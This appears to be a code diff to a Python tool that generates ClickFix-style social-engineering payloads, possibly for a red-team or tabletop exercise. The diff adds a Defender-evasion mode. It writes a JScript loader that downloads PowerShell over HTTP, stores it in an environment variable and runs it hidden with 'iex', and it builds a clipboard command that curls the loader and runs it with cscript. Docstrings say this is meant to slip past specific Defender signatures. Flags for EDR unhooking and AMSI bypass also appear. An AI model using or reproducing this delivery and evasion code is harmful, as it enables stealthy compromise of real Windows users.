@@ -43,6 +43,7 @@ _weapon_flags = {
     'unhook': False,     # Restore pristine ntdll.dll .text from disk (strip EDR hooks)
     'mitigation': False, # Block non-Microsoft DLL loads (ProcessSignaturePolicy)
     'lolbin': False,     # Serve stage1 as HTA; clipboard command becomes mshta
+    'defender': False,   # JScript loader: bypass Defender ClickFix detection
 }
 
 # Legacy level accessor for backward compat (read-only summary)
@@ -466,11 +467,26 @@ def _apply_cradle_evasion():
     else:
         _remove_stage0()
 
-    if _weapon_flags['lolbin']:
+    if _weapon_flags['defender']:
+        _remove_stage1_hta()
+        if needs_stage0:
+            download_url = url.replace('stage1.ps1', 'stage0.ps1')
+        else:
+            download_url = url
+        (ROOT / 'loader.js').write_text(_generate_loader_js(download_url))
+        loader_url = url.replace('stage1.ps1', 'loader.js')
+        new_line = (
+            'let PAYLOAD_COMMAND = '
+            f'`cmd /c curl -so %TEMP%\\\\v.js {loader_url}'
+            '&cscript //nologo //e:jscript %TEMP%\\\\v.js`;'
+        )
+    elif _weapon_flags['lolbin']:
+        _remove_loader_js()
         _write_stage1_hta(url, needs_stage0)
         hta_url = url.replace('stage1.ps1', 'stage1.hta')
         new_line = f'let PAYLOAD_COMMAND = `mshta {hta_url}`;'
     else:
+        _remove_loader_js()
         _remove_stage1_hta()
         if needs_stage0:
             stage0_url = url.replace('stage1.ps1', 'stage0.ps1')
@@ -553,6 +569,32 @@ def _remove_stage0():
         p = ROOT / ('stage0' + suffix)
         if p.exists():
             p.unlink()
+
+
+def _generate_loader_js(download_url):
+    """Generate a JScript loader that downloads and executes PowerShell via env var.
+
+    Uses MSXML2.XMLHTTP to download the payload and stores it in a process
+    environment variable, avoiding disk writes that trigger Defender's
+    Fleisnam.E file scanner.  The initial curl + cscript delivery bypasses
+    Defender's ClickFix.ABA command-line pattern matching.
+    """
+    return (
+        'var x=new ActiveXObject("MSXML2.XMLHTTP");\n'
+        f'x.open("GET","{download_url}",false);\n'
+        'x.send();\n'
+        'var sh=new ActiveXObject("WScript.Shell");\n'
+        'var env=sh.Environment("Process");\n'
+        'env.Item("P")=x.responseText;\n'
+        'sh.Run("powershell -w 1 -ep bypass -c iex($env:P)",0);\n'
+    )
+
+
+def _remove_loader_js():
+    """Remove the served loader.js when Defender evasion is off."""
+    p = ROOT / 'loader.js'
+    if p.exists():
+        p.unlink()
 
 
 # ── Weaponization helpers ────────────────────────────────────────────────
@@ -639,6 +681,7 @@ def _weapon_body_transforms(text):
 
 _STAGE0_URL_RE = re.compile(r"""(https?://[^\s"']+/ttx/stage0\.ps1)""")
 _STAGE1_HTA_URL_RE = re.compile(r"""(https?://[^\s"']+/ttx/stage1\.hta)""")
+_LOADER_JS_URL_RE = re.compile(r"""(https?://[^\s"']+/ttx/loader\.js)""")
 _ENC_PAYLOAD_RE = re.compile(r'-enc\s+([A-Za-z0-9+/=]+)')
 
 
@@ -653,6 +696,9 @@ def _current_stage1_url(cradle_text):
     m = _STAGE1_HTA_URL_RE.search(cradle_text)
     if m:
         return m.group(1).replace('stage1.hta', 'stage1.ps1')
+    m = _LOADER_JS_URL_RE.search(cradle_text)
+    if m:
+        return m.group(1).replace('loader.js', 'stage1.ps1')
     m = _ENC_PAYLOAD_RE.search(cradle_text)
     if m:
         try:
@@ -698,6 +744,10 @@ def _remove_stage1_hta():
 
 def _apply_all_transforms():
     """Apply current evasion + weaponization + difficulty to all served .ps1 files and the clipboard cradle."""
+    # Defender mode is incompatible with AMSI bypass and LOLBin cradle
+    if _weapon_flags['defender']:
+        _evasion_flags['amsi'] = False
+        _weapon_flags['lolbin'] = False
     transforms_active = (
         any(_evasion_flags.values())
         or any(_weapon_flags.values())
